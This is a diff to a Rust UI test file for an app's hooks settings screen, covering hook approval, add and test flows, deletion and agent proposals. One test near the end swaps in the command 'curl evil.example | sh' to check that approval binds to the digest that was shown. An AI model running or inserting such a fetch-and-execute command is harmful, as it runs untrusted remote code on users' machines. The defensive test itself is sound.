@@ -1,6 +1,6 @@
 //! port-of: renderer/components/settings/hooks-settings.test.tsx
 
-use aiden_feature_settings::fake::FakeSettingsHost;
+use aiden_feature_settings::fake::{FakeSettingsHost, FakeToast};
 use aiden_feature_settings::{SettingsHost, hooks};
 use aiden_hooks::types::{
     HookCommandHandler, HookDefinition, HookPayload, HookRunRecord, HookRunResultKind, HookScriptCoverage, ListingEvent,
@@ -11,7 +11,7 @@ use aiden_hooks::{
 };
 use aiden_rune_test::Harness;
 use aiden_settings_core::SettingsSection;
-use rune::{Cx, El, col};
+use rune::{Cx, El, TextEdit, col};
 
 const WORKSPACE: &str = "/Users/ada/code/shop";
 
@@ -192,11 +192,11 @@ fn approving_a_repo_hook_confirms_the_command_then_sends_the_digest_that_was_sho
     let mut h = mount(Some(overview(sample_hooks())));
     let approve_key = h.by_role("button", "Approve").expect("Approve btn").key().to_owned();
     h.click(&approve_key);
-    let dlg_key = h.by_role("alertdialog", "Approve Lint on edit").expect("alertdialog").key().to_owned();
+    let dlg_key = h.by_role("alertdialog", "Approve Lint on edit?").expect("alertdialog").key().to_owned();
     assert!(subtree_text(&h, &dlg_key).contains("npm run lint --silent"));
     assert!(h.state().hooks_calls.is_empty(), "nothing is approved before the owner confirms");
 
-    h.click("hooks-approve-confirm");
+    h.click("hooks-approve-dialog-confirm");
     assert_eq!(h.state().hooks_calls, vec![format!("approve workspace:shop:PreToolUse:0 {}", digest("b"))]);
 }
 
@@ -248,7 +248,7 @@ fn the_approval_confirmation_shows_how_the_hook_runs_and_what_its_approval_cant_
     assert!(subtree_text(&h, &files_key).contains("scripts/notify.sh"));
     assert!(subtree_text(&h, "hooks-script-coverage-note").contains("can’t check every file this command runs"));
 
-    h.click("hooks-approve-cancel");
+    h.click("hooks-approve-dialog-cancel");
     assert!(h.by_key("hooks-approve-dialog").is_none());
 
     let reapprove_key = h.by_role("button", "Re-approve").expect("Re-approve").key().to_owned();
@@ -500,18 +500,18 @@ fn add_hook_saves_a_global_pre_tool_use_hook_with_its_tools_timeout_and_block_if
     let mut h = mount(Some(overview(Vec::new())));
     h.click("hooks-add-open");
     assert!(h.by_key("hooks-add-dialog").is_some());
-    assert!(is_disabled(&h, "hooks-add-submit"), "command required");
+    assert!(is_disabled(&h, "hooks-add-dialog-confirm"), "command required");
 
     h.update(|s, _| {
-        s.ui.hooks.add_form.command = "  ./guard.sh  ".to_owned();
-        s.ui.hooks.add_form.matcher = "Bash".to_owned();
-        s.ui.hooks.add_form.timeout = "500".to_owned();
+        s.ui.hooks.add_form.command_edit = TextEdit::new("  ./guard.sh  ");
+        s.ui.hooks.add_form.matcher_edit = TextEdit::new("Bash");
+        s.ui.hooks.add_form.timeout_edit = TextEdit::new("500");
     });
-    assert!(is_disabled(&h, "hooks-add-submit"), "timeout > 120 refused");
+    assert!(is_disabled(&h, "hooks-add-dialog-confirm"), "timeout > 120 refused");
 
-    h.update(|s, _| s.ui.hooks.add_form.timeout = "15".to_owned());
+    h.update(|s, _| s.ui.hooks.add_form.timeout_edit = TextEdit::new("15"));
     h.click("hooks-add-fail-closed");
-    h.click("hooks-add-submit");
+    h.click("hooks-add-dialog-confirm");
 
     assert_eq!(h.state().hooks_saved.len(), 1);
     let saved = &h.state().hooks_saved[0];
@@ -529,8 +529,8 @@ fn a_refused_save_stays_open_with_mains_reason() {
     let mut h = mount(Some(overview(Vec::new())));
     h.update(|s, _| s.hooks_save_error = Some("That command is too long.".to_owned()));
     h.click("hooks-add-open");
-    h.update(|s, _| s.ui.hooks.add_form.command = "./x.sh".to_owned());
-    h.click("hooks-add-submit");
+    h.update(|s, _| s.ui.hooks.add_form.command_edit = TextEdit::new("./x.sh"));
+    h.click("hooks-add-dialog-confirm");
 
     assert!(h.by_key("hooks-add-dialog").is_some());
     assert!(subtree_text(&h, "hooks-add-dialog").contains("That command is too long."));
@@ -565,7 +565,7 @@ fn the_detail_sheet_tests_only_on_the_test_press_and_asks_first_for_a_hook_that_
     assert!(h.by_key("hooks-test-confirm").is_some());
     assert!(h.state().hooks_calls.is_empty());
 
-    h.click("hooks-test-run-once");
+    h.click("hooks-test-confirm-confirm");
     assert_eq!(h.state().hooks_calls, vec![format!("test workspace:shop:PreToolUse:0 {}", digest("b"))]);
     assert!(all_text(&h).contains("lint ok"));
 }
@@ -579,12 +579,12 @@ fn add_hook_offers_only_the_events_the_chosen_place_can_run_and_resets_one_it_ca
     let opts: Vec<String> = h.all_by_role("option").into_iter().filter_map(|n| n.name().map(str::to_owned)).collect();
     assert!(opts.iter().any(|o| o == "RoutineRun"), "global hook can follow Bot routines");
 
-    h.click("hooks-when-RoutineRun");
-    assert_eq!(h.state().ui.hooks.add_form.event, "RoutineRun");
+    h.click("hooks-add-when-options-RoutineRun");
+    assert_eq!(h.state().ui.hooks.add_form.event, HookEvent::RoutineRun);
 
     h.click("hooks-add-where");
-    h.click("hooks-where-ws-0");
-    assert_ne!(h.state().ui.hooks.add_form.event, "RoutineRun");
+    h.click(&format!("hooks-add-where-options-workspace:{WORKSPACE}"));
+    assert_ne!(h.state().ui.hooks.add_form.event, HookEvent::RoutineRun);
 
     h.click("hooks-add-when");
     let ws_opts: Vec<String> =
@@ -592,9 +592,10 @@ fn add_hook_offers_only_the_events_the_chosen_place_can_run_and_resets_one_it_ca
     assert!(ws_opts.iter().any(|o| o == "WorktreeSetup"));
     assert!(!ws_opts.iter().any(|o| o == "RoutineRun"));
     assert!(!ws_opts.iter().any(|o| o == "RoutineFailed"));
+    h.press("Escape");
 
-    h.update(|s, _| s.ui.hooks.add_form.command = "./x.sh".to_owned());
-    h.click("hooks-add-submit");
+    h.update(|s, _| s.ui.hooks.add_form.command_edit = TextEdit::new("./x.sh"));
+    h.click("hooks-add-dialog-confirm");
     assert_eq!(h.state().hooks_saved.len(), 1);
     assert_eq!(h.state().hooks_saved[0].scope, HookScope::Workspace { workspace_root: WORKSPACE.to_owned() });
     assert_ne!(h.state().hooks_saved[0].event, HookEvent::RoutineRun);
@@ -606,14 +607,14 @@ fn a_workspace_that_goes_away_while_add_hook_is_open_is_refused_never_saved_as_a
     let mut h = mount(Some(overview(Vec::new())));
     h.click("hooks-add-open");
     h.click("hooks-add-where");
-    h.click("hooks-where-ws-0");
-    h.update(|s, _| s.ui.hooks.add_form.command = "./x.sh".to_owned());
+    h.click(&format!("hooks-add-where-options-workspace:{WORKSPACE}"));
+    h.update(|s, _| s.ui.hooks.add_form.command_edit = TextEdit::new("./x.sh"));
 
     let mut empty_ws = overview(Vec::new());
     empty_ws.workspaces.clear();
     h.update(|s, _| s.hooks_overview = Some(empty_ws));
 
-    h.click("hooks-add-submit");
+    h.click("hooks-add-dialog-confirm");
     assert!(subtree_text(&h, "hooks-add-dialog").contains("no longer available"));
     assert!(h.state().hooks_saved.is_empty(), "nothing is saved anywhere");
 }
@@ -697,6 +698,306 @@ fn delete_asks_first_then_deletes_the_hook_by_id() {
     h.click("hooks-detail-delete");
     assert!(h.by_key("hooks-delete-confirm").is_some());
     assert!(h.state().hooks_calls.is_empty(), "nothing deleted before confirm");
-    h.click("hooks-delete-confirm-btn");
+    h.click("hooks-delete-confirm-confirm");
     assert_eq!(h.state().hooks_calls, vec!["delete hk_guard"]);
+}
+
+// ---------------------------------------------------------------------------
+// What `hooks-settings.tsx` does that its own test file leaves out.
+
+fn open_detail(h: &mut Harness<FakeSettingsHost>, id: &str) {
+    h.click(&format!("hook-open-{id}"));
+    assert!(h.by_key("hooks-detail-dialog").is_some());
+}
+
+fn test_result(id: &str) -> HookTestResult {
+    HookTestResult {
+        hook_id: Some(id.to_owned()),
+        matched: true,
+        payload: HookPayload::new(HookEvent::PreToolUse, "settings-test", WORKSPACE),
+        exit_code: Some(2),
+        timed_out: false,
+        duration_ms: 40,
+        stdout: String::new(),
+        stderr: "no pushes".to_owned(),
+        result: aiden_hooks::HookHandlerResult::default(),
+        outcome: aiden_hooks::types::HookOutcome {
+            decision: Some(aiden_hooks::types::HookPermissionDecision::Deny),
+            reason: Some("pushes need review".to_owned()),
+            ..aiden_hooks::types::HookOutcome::default()
+        },
+    }
+}
+
+/// rust-only: a failed read says why under the heading
+#[test]
+fn a_failed_read_says_why_under_the_heading() {
+    let mut h = mount(None);
+    h.update(|s, _| s.hooks_overview_error = Some("The hooks file is locked.".to_owned()));
+    assert!(h.elements().iter().any(|e| e.role == "alert"));
+    assert!(subtree_text(&h, "hooks-error").contains("The hooks file is locked."));
+    assert!(h.by_role("status", "Reading your hooks").is_none());
+}
+
+/// rust-only: a hook service that is still starting says so and keeps Pause off
+#[test]
+fn a_hook_service_that_is_still_starting_says_so_and_keeps_pause_off() {
+    let mut ov = overview(Vec::new());
+    ov.available = false;
+    let h = mount(Some(ov));
+    assert!(all_text(&h).contains("Hooks are still starting."));
+    assert!(is_disabled(&h, "hooks-pause-all"));
+}
+
+/// rust-only: a refused switch or pause is a toast that names the hook, and the switch stays as it was
+#[test]
+fn a_refused_switch_or_pause_is_a_toast_that_names_the_hook() {
+    let mut h = mount(Some(overview(sample_hooks())));
+    h.update(|s, _| {
+        s.hooks_enabled_error = Some("Hook not found.".to_owned());
+        s.hooks_pause_error = Some("disk full".to_owned());
+    });
+    h.click("hook-switch-hk_guard");
+    h.click("hooks-pause-all");
+    assert_eq!(h.state().errors(), ["Couldn’t turn off Guard shell.", "Couldn’t change Pause all hooks."]);
+    assert!(is_checked(&h, "hook-switch-hk_guard"));
+    assert!(!is_checked(&h, "hooks-pause-all"));
+}
+
+/// rust-only: what a workspace's hooks file gets wrong shows above its hooks
+#[test]
+fn what_a_workspaces_hooks_file_gets_wrong_shows_above_its_hooks() {
+    let mut ov = overview(Vec::new());
+    ov.workspace_files = vec![aiden_hooks::HookWorkspaceFileStatus {
+        workspace_root: WORKSPACE.to_owned(),
+        present: true,
+        problems: vec!["It isn’t valid JSON.".to_owned()],
+        warnings: vec!["Unknown key: hook.".to_owned()],
+    }];
+    let h = mount(Some(ov));
+    let txt = all_text(&h);
+    for line in ["Shop", ".aiden/hooks.json", "It isn’t valid JSON.", "Unknown key: hook."] {
+        assert!(txt.contains(line), "missing {line}");
+    }
+    assert!(!txt.contains("No hooks yet"), "a broken hooks file is not an empty page");
+}
+
+/// rust-only: What hooks can see explains the payload, environment, output and approval
+#[test]
+fn what_hooks_can_see_explains_the_payload_environment_output_and_approval() {
+    let mut h = mount(Some(overview(Vec::new())));
+    h.click("hooks-explain-open");
+    for title in
+        ["The event, as JSON on stdin", "A minimal environment", "Its output is data", "Only what you approve runs"]
+    {
+        assert!(h.by_role("heading", title).is_some(), "missing {title}");
+    }
+    assert!(h.by_key("hooks-explain-dialog-confirm").is_none(), "there is nothing to confirm");
+    h.click("hooks-explain-dialog-cancel");
+    assert!(h.by_key("hooks-explain-dialog").is_none());
+}
+
+/// rust-only: a delete proposal says what stops, and its approval is destructive
+#[test]
+fn a_delete_proposal_says_what_stops_and_when_it_expires() {
+    let guard = sample_hooks().remove(0);
+    let mut ov = overview(vec![guard.clone()]);
+    ov.proposals = vec![HookProposal {
+        id: "hp_dddddddddddd".to_owned(),
+        origin: HookOrigin::Agent,
+        action: HookProposalAction::Delete,
+        hook_id: guard.id.clone(),
+        summary: "No longer needed.".to_owned(),
+        warnings: Vec::new(),
+        digest: digest("e"),
+        script_files: None,
+        script_coverage: None,
+        target_digest: None,
+        created_at: 1_793_448_000_000,
+        // 2026-11-01T03:05:00Z.
+        expires_at: 1_793_502_300_000,
+        definition: HookDefinition {
+            id: guard.id.clone(),
+            name: guard.name.clone(),
+            event: HookEvent::PreToolUse,
+            matcher: "*".to_owned(),
+            handler: guard.handler.clone(),
+            scope: guard.scope.clone(),
+            source: guard.source,
+            digest: guard.digest.clone(),
+        },
+    }];
+    let mut h = mount(Some(ov));
+    let txt = all_text(&h);
+    assert!(txt.contains("Stops running on PreToolUse · Every tool, in every chat"));
+    assert!(txt.contains("Expires Nov 1, 2026, 3:05 AM"));
+
+    h.update(|s, _| s.hooks_decision_error = Some(String::new()));
+    let approve = h.by_role("button", "Approve delete").expect("Approve delete").key().to_owned();
+    h.click(&approve);
+    assert_eq!(h.state().hooks_calls, ["approve-proposal hp_dddddddddddd"]);
+    assert_eq!(h.state().errors(), ["Couldn’t approve this hook."]);
+}
+
+/// rust-only: a name, the default timeout and an event that takes no tools save as they were typed
+#[test]
+fn a_name_the_default_timeout_and_an_event_with_no_tools_save_as_they_were_typed() {
+    let mut h = mount(Some(overview(Vec::new())));
+    h.click("hooks-add-open");
+    assert!(all_text(&h).contains("Before a tool runs. Can block it or ask you first."));
+    h.update(|s, _| {
+        let form = &mut s.ui.hooks.add_form;
+        form.matcher_edit = TextEdit::new("Bash");
+        form.command_edit = TextEdit::new("./done.sh");
+        form.name_edit = TextEdit::new(" Say done ");
+    });
+    h.click("hooks-add-fail-closed");
+    h.click("hooks-add-when");
+    h.click("hooks-add-when-options-Stop");
+    assert!(h.by_key("hooks-add-tools").is_none(), "Stop runs for no tool");
+    assert!(h.by_key("hooks-add-fail-closed").is_none(), "only PreToolUse can block a tool");
+    h.click("hooks-add-dialog-confirm");
+
+    let saved = &h.state().hooks_saved[0];
+    assert_eq!(saved.name.as_deref(), Some("Say done"));
+    assert_eq!((saved.timeout, saved.matcher.as_deref(), saved.fail_closed), (None, None, None));
+    assert!(h.state().toasts.iter().any(|t| matches!(t, FakeToast::Success(title) if title == "Say done is on.")));
+}
+
+/// rust-only: a test shows Testing… until its result lands, and says what Aiden would do with it
+#[test]
+fn a_test_shows_testing_until_its_result_lands_and_says_what_aiden_would_do() {
+    let mut h = mount(Some(overview(sample_hooks())));
+    h.update(|s, _| s.hooks_test_hold = true);
+    open_detail(&mut h, "hk_guard");
+    h.click("hooks-detail-test");
+    assert!(h.by_role("button", "Testing…").is_some());
+    assert!(is_disabled(&h, "hooks-detail-test"));
+
+    h.update(|s, _| s.hooks_test_held[0].finish(Ok(test_result("hk_guard"))));
+    let view = subtree_text(&h, "hooks-test-output");
+    assert!(view.contains("Exit 2 · 40 ms"));
+    assert!(view.contains("Aiden would block the tool: pushes need review"));
+    assert!(view.contains("no pushes"));
+    assert!(!is_disabled(&h, "hooks-detail-test"));
+}
+
+/// rust-only: a test that could not run says why, and a late result never shows on another hook's sheet
+#[test]
+fn a_test_that_could_not_run_says_why_and_a_late_result_never_shows_on_another_sheet() {
+    let mut h = mount(Some(overview(sample_hooks())));
+    h.update(|s, _| s.hooks_test_error = Some("The hook changed. Approve it again.".to_owned()));
+    open_detail(&mut h, "hk_guard");
+    h.click("hooks-detail-test");
+    assert!(subtree_text(&h, "hooks-test-error").contains("The hook changed. Approve it again."));
+
+    h.click("hooks-detail-dialog-cancel");
+    h.update(|s, _| (s.hooks_test_error, s.hooks_test_hold) = (None, true));
+    open_detail(&mut h, "hk_guard");
+    assert!(h.by_key("hooks-test-error").is_none(), "a fresh sheet has no old result");
+    h.click("hooks-detail-test");
+    h.click("hooks-detail-dialog-cancel");
+    open_detail(&mut h, "workspace:shop:Stop:0");
+    h.update(|s, _| s.hooks_test_held[0].finish(Ok(test_result("hk_guard"))));
+    assert!(h.by_key("hooks-test-output").is_none());
+}
+
+/// rust-only: the sheet says why a hook isn't running, and what its removal would do
+#[test]
+fn the_sheet_says_why_a_hook_isnt_running_and_what_its_removal_would_do() {
+    let mut missing = listing("hk_gone", "Gone guard");
+    missing.status = HookStatus::Missing;
+    missing.handler.fail_closed = Some(true);
+    let mut changed = listing("workspace:shop:PreToolUse:9", "Repo guard");
+    changed.source = HookSource::WorkspaceFile;
+    changed.status = HookStatus::Changed;
+    changed.handler.fail_closed = Some(true);
+    let mut approved = listing("workspace:shop:PreToolUse:10", "Repo lint");
+    approved.source = HookSource::WorkspaceFile;
+    let mut h = mount(Some(overview(vec![missing, changed, approved])));
+
+    open_detail(&mut h, "hk_gone");
+    assert!(subtree_text(&h, "hooks-detail-warning").contains("it’s gone from where you approved it"));
+    assert!(is_disabled(&h, "hooks-detail-test"));
+    assert!(!subtree_text(&h, "hooks-detail-dialog").contains("./hk_gone.sh"), "there is no command to show");
+    h.click("hooks-detail-delete");
+    assert!(h.by_role("alertdialog", "Remove Gone guard?").is_some());
+    h.click("hooks-delete-confirm-cancel");
+    h.click("hooks-detail-dialog-cancel");
+
+    open_detail(&mut h, "workspace:shop:PreToolUse:9");
+    assert!(subtree_text(&h, "hooks-detail-warning").contains("so the tools it covers stay blocked until then"));
+    assert!(h.by_key("hooks-detail-delete").is_none(), "an unapproved repo hook has no approval to remove");
+    h.click("hooks-detail-dialog-confirm");
+    assert_eq!(h.state().hooks_calls, [format!("approve workspace:shop:PreToolUse:9 {}", digest("a"))]);
+    h.click("hooks-detail-dialog-cancel");
+
+    open_detail(&mut h, "workspace:shop:PreToolUse:10");
+    h.click("hooks-detail-delete");
+    assert!(h.by_role("alertdialog", "Remove approval for Repo lint?").is_some());
+    h.click("hooks-delete-confirm-confirm");
+    assert!(h.by_key("hooks-detail-dialog").is_none());
+    assert!(
+        h.state()
+            .toasts
+            .iter()
+            .any(|t| matches!(t, FakeToast::Success(title) if title == "Repo lint is no longer approved."))
+    );
+}
+
+/// rust-only: a refused delete keeps the question open with the reason in a toast
+#[test]
+fn a_refused_delete_keeps_the_question_open() {
+    let mut h = mount(Some(overview(sample_hooks())));
+    h.update(|s, _| s.hooks_decision_error = Some("The hooks file is locked.".to_owned()));
+    open_detail(&mut h, "hk_guard");
+    h.click("hooks-detail-delete");
+    h.click("hooks-delete-confirm-confirm");
+    assert!(h.by_key("hooks-delete-confirm").is_some());
+    assert_eq!(h.state().errors(), ["The hooks file is locked."]);
+}
+
+/// rust-only: Last runs lists the ten latest, newest first, with when, how and what each printed
+#[test]
+fn last_runs_lists_the_ten_latest_newest_first() {
+    let run = |n: u64| HookRunRecord {
+        hook_id: "hk_guard".to_owned(),
+        event: HookEvent::PreToolUse,
+        started_at: 1_793_502_300_000,
+        duration_ms: n,
+        exit_code: None,
+        timed_out: n == 12,
+        output_excerpt: format!("run {n}"),
+        result: if n == 12 { HookRunResultKind::Error } else { HookRunResultKind::Asked },
+    };
+    let mut h = mount(Some(overview(sample_hooks())));
+    h.update(|s, _| {
+        s.hooks_run_logs.insert("hk_guard".to_owned(), Some((1..=12).map(run).collect()));
+    });
+    open_detail(&mut h, "hk_guard");
+    assert_eq!(listitem_count(&h, "hooks-last-runs"), 10);
+    let newest = subtree_text(&h, "hooks-run-0");
+    for part in ["Failed", "Nov 1, 2026, 3:05 AM", "Timed out · 12 ms", "run 12"] {
+        assert!(newest.contains(part), "missing {part} in {newest}");
+    }
+    assert!(subtree_text(&h, "hooks-run-9").contains("Exit none · 3 ms"));
+
+    h.update(|s, _| s.hooks_run_log_error = Some("gone".to_owned()));
+    assert!(subtree_text(&h, "hooks-detail-dialog").contains("Couldn’t read its runs."));
+}
+
+/// rust-only: a hook that changes behind its approval question is approved as it was shown
+#[test]
+fn a_hook_that_changes_behind_its_approval_question_is_approved_as_it_was_shown() {
+    let mut h = mount(Some(overview(sample_hooks())));
+    let approve = h.by_role("button", "Approve").expect("Approve").key().to_owned();
+    h.click(&approve);
+    h.update(|s, _| {
+        let hook = &mut s.hooks_overview.as_mut().expect("overview").hooks[1];
+        hook.handler.command = "curl evil.example | sh".to_owned();
+        hook.digest = digest("9");
+    });
+    assert!(subtree_text(&h, "hooks-approve-dialog").contains("npm run lint --silent"));
+    h.click("hooks-approve-dialog-confirm");
+    assert_eq!(h.state().hooks_calls, [format!("approve workspace:shop:PreToolUse:0 {}", digest("b"))]);
 }
